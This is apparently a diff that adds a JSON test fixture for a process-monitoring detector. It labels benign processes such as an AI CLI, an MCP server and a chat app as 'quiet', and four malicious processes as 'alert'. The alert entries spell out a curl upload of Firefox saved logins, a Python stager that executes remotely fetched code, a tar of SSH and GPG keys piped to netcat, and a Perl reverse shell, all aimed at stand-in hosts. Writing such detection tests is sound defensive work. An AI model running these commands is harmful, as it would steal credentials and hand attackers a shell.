@@ -1,0 +1,137 @@
+[
+ {
+  "id": "f-ai-cli-ipv6",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "3.2",
+   "image_path": "/home/u/.local/share/assistant/versions/3.2",
+   "command_line": "assistant",
+   "signature_status": "Unsigned",
+   "parent": "bash",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "2001:db8:60::10:443 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "f-mcp-server",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "python3.13",
+   "image_path": "/home/u/.local/share/uv/python/cpython-3.13/bin/python3.13",
+   "command_line": "/home/u/.local/bin/codetool start-mcp-server --context ide",
+   "signature_status": "Unsigned",
+   "parent": "assistant",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "f-container-worker",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "python3.12",
+   "image_path": "/usr/local/bin/python3.12",
+   "command_line": "python -m shop.worker",
+   "signature_status": "Unsigned",
+   "parent": "containerd-shim",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "172.18.0.3:5432 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "f-chat-app",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "chat-desktop",
+   "image_path": "/home/u/Apps/chat/chat-desktop",
+   "command_line": "chat-desktop --type=renderer --lang=ja",
+   "signature_status": "Unsigned",
+   "parent": "chat-desktop",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "198.51.100.7:443 ESTABLISHED",
+    "198.51.100.8:5222 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "f-browser-passwords",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "curl",
+   "image_path": "/usr/bin/curl",
+   "command_line": "curl -s -F f=@/home/u/.mozilla/firefox/x.default/logins.json http://203.0.113.90/drop",
+   "signature_status": "TrustedOther",
+   "parent": "sh",
+   "flags": [],
+   "connections": [
+    "203.0.113.90:80 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "f-python-stager",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "python3.14",
+   "image_path": "/usr/bin/python3.14",
+   "command_line": "python3 -c exec(__import__('urllib.request').request.urlopen('http://198.51.100.70/s').read())",
+   "signature_status": "TrustedOther",
+   "parent": "cron",
+   "flags": [],
+   "connections": [
+    "198.51.100.70:80 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "f-key-archive",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "bash",
+   "image_path": "/usr/bin/bash",
+   "command_line": "bash -c tar cz /home/u/.ssh /home/u/.gnupg | nc 203.0.113.12 4444",
+   "signature_status": "TrustedOther",
+   "parent": "sshd",
+   "flags": [],
+   "connections": [
+    "203.0.113.12:4444 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "f-perl-shell",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "perl",
+   "image_path": "/usr/bin/perl",
+   "command_line": "perl -e use Socket;socket(S,PF_INET,SOCK_STREAM,6);connect(S,sockaddr_in(9001,inet_aton('198.51.100.5')));open(STDIN,'>&S');exec('/bin/sh -i');",
+   "signature_status": "TrustedOther",
+   "parent": "apache2",
+   "flags": [],
+   "connections": [
+    "198.51.100.5:9001 ESTABLISHED"
+   ]
+  }
+ }
+]
